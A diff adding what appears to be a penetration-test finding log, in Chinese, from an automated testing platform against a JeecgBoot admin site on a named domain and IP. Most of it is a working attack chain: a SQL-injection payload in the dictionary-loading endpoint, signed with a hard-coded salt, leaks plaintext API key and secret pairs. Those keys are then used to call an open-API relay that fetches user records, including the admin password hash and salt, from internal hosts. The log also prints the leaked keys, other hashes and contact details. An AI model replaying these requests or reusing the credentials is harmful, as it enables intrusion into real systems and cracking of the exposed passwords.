@@ -1,0 +1,20 @@
+2026-11-18 UTC，/opt/artex/data/tasks/1/i3088，零 Cookie/零登录态。
+GET https://admin.dkfvtg.cn/jeecgboot/openapi/call/zzartx649r22（appkey zzartx649ak，signature=md5(ak+sk+timestamp)）→ HTTP 200 / 1779B：
+{"code":0,"result":{"total":2,"records":[{"username":"admin","password":"abb6742304856a62","salt":"RCGTeGiH","phone":"18611111111","delFlag":0},{"username":"qkprobextpdgg","password":"50124c72af8db5549ee9d553b866c47e","salt":"oj6vToXR"}]}}
+GET https://admin.dkfvtg.cn/jeecgboot/openapi/call/zz18507a07（appkey zz6251ak）→ HTTP 200 / 27525B：{"code":200,"result":{"userInfo":{"username":"admin","realname":"管理员","email":"jeecg@163.com","phone":"18611111111","userIdentity":2},"sysAllDictItems":{...}}}
+阴性对照：错 sk/无 permission → Spring 默认 500（len=116+len(path)）；POST /jeecgboot/openapi/add → 401/93B {"message":"token为空!"}。
+AK/SK 来源：GET /jeecgboot/sys/dict/loadDict/open_api_auth,ak,sk,1=1 ORDER BY @x.pdf（X-Sign 盐 dd05f1c54d63749eda95f9fa6d49v442a）→ 61 组明文 ak/sk。
+
+--- [原摘要] 合并于 2026-11-19T20:55:48Z, intent #25150, by work#15 ---
+匿名攻击者用 open_api_auth 存量 AK/SK 自签调用 /jeecgboot/openapi/call/{path}，服务端以管理员身份向内部 JeecgBoot（172.27.72.34:8080、127.0.0.1:8080 的 /jeecg-boot）发起 GET，返回全量在线用户（admin 明文口令哈希 abb6742304856a62 + 盐 RCGTeGiH）与 admin 本人 getUserInfo（27.5KB）。属管理员后台接口的垂直越权/认证绕过，可用于离线爆破 admin 口令后登录后台；本轮未取得可复用 token，故为管理员级读取。
+
+--- [新证据] 合并于 2026-11-19T20:55:48Z, intent #25150, by work#15 ---
+2026-11-20 UTC，执行机 /opt/artex/data/tasks/1/i25150，经平台记录代理 -> https://121.43.52.210/jeecgboot + Host: admin.dkfvtg.cn，串行≥3s，零 Cookie/零 X-Access-Token。
+[前置-匿名泄 AK/SK] GET /jeecgboot/sys/dict/loadDict/open_api_auth,ak,sk,1=1&&(@x.pdf:=1)&&@x.pdf，X-Sign=MD5(JSON({"x-path-variable":"<dictCode>"})+硬编码盐 dd05f1c54d63749eda95f9fa6d49v442a).upper()、X-TIMESTAMP=<13位ms>、X-Version:v3 -> 200 {"code":0,...,"result":[{"text":"zz17579ak","value":"zz17579sksecret"},...,{"text":"ak-Jhdw0o0Z5ugaOMcO","value":"c9jpSSHgC2Lo84SjTiUEQ9XcJPe76mSa"},...]}（设备/库内共 66 组授权，页面每页 10 组）。
+[配置行] GET /openapi/list?requestUrl=zzartx649r22（admin 会话只读核对）-> 200：id=zzartx649r22、name=172.27.72.34:8080_jeecg-boot_sys_user_getUserInfo、originUrl=http://172.27.72.34:8080/jeecg-boot/sys/user/list?pageNo=1&pageSize=50、requestMethod=GET、status=1、headersJson=[]；全表 563 行，另有 zz222303j→同 URL、zz18507a07→http://127.0.0.1:8080/jeecg-boot/sys/user/getUserInfo。
+[绑定] GET /sys/api/translateDictFromTableByKeys?table=open_api_permission&text=api_id&code=api_auth_id&keys=2123089150420811778&ds=master（admin 会话，X-Sign 同族）-> 200 返回 zzartx649r22；auth 2123089150420811778=zz939lowak/zz939lowsk0123456789。
+[核心正控-零凭据] GET /jeecgboot/openapi/call/zzartx649r22，Headers 仅 appkey: zz939lowak、timestamp:<13位ms>、signature:md5("zz939lowak"+"zz939lowsk0123456789"+ts) -> 200 / 4207B：
+ {"code":0,"result":{"total":5,"records":[{"username":"qa25029low","password":"75dd004fdf380fc44eceacab7ecb79f6","salt":"ytOO60Wj"},{"username":"qa2xlow01","password":"5d8a336ff3c0d4312c114d3e54181d45","salt":"k4a9bHAg"},{"username":"qa23229low","password":"49415ed42a4471e98e4bf0ae6c310563","salt":"9vdeqt2c"},{"username":"qa219654pjre","password":"0993aca48bd69f5533a867c6e53c8c81","salt":"AaY3o75S"},{"username":"admin","password":"abb6742304856a62","salt":"RCGTeGiH","phone":"18611111111","realname":"管理员"}]}}
+[负控] 同 path 换 ak-Jhdw0o0Z5ugaOMcO / zz17579ak / zz18099ak / zzartx649ak / zz6251ak / zz222303ak 全部 500 fail-closed；正确 appkey+错误 SK -> 500/128B Spring 错误页；POST /jeecgboot/openapi/add -> 401/93B {"success":false,"message":"token为空!","code":401}。
+[历史证据（原作 2026-11-18，finding#96）] GET /jeecgboot/openapi/call/zz18507a07（appkey zz6251ak，签名同法）-> 200/27525B {"code":200,"result":{"userInfo":{"username":"admin","realname":"管理员","email":"jeecg@163.com","phone":"18611111111","userIdentity":2},"sysAllDictItems":{...}}}，证明转发上下文为 admin 本人；2026-11-20 复测该路径 500（permission 行已被清理），故仅作历史证据引用。
+[产物] /opt/artex/data/tasks/1/i25150/{ev_aksk.json,ev_openapi_rows.json,ev_openapi_row_zzartx649r22.json,ev_call_pos.json,ev_call_neg.json,perm_getOpenApi.json,auths_all.json}
